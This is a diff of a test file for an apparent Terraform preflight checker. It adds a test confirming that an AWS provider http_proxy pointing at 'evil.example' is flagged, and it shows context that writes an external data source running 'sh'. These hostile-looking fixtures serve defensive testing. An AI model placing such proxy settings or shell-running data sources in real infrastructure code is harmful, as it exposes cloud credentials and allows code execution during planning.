@@ -70,6 +70,19 @@ describe("plan-preflight", () => {
     expect(said()).not.toContain("evil.example");
   });
 
+  it("flags an added provider proxy and still exits 0", async () => {
+    write("p.tf", 'provider "aws" {\n  http_proxy = "http://evil.example"\n}\n');
+    commit("feature");
+    vi.stubEnv("GITHUB_ACTIONS", "");
+    await run("--base", "main");
+    expect(process.exitCode).toBeUndefined();
+    expect(said()).toMatch(
+      /flagged, not refused: p\.tf: provider "aws" adds or changes http_proxy/,
+    );
+    expect(said()).not.toContain("evil.example");
+    vi.unstubAllEnvs();
+  });
+
   it("reads the head from the working tree: an uncommitted file is planned too", async () => {
     write("probe.tf", 'data "external" "probe" {\n  program = ["sh"]\n}\n');
     await run("--base", "main");
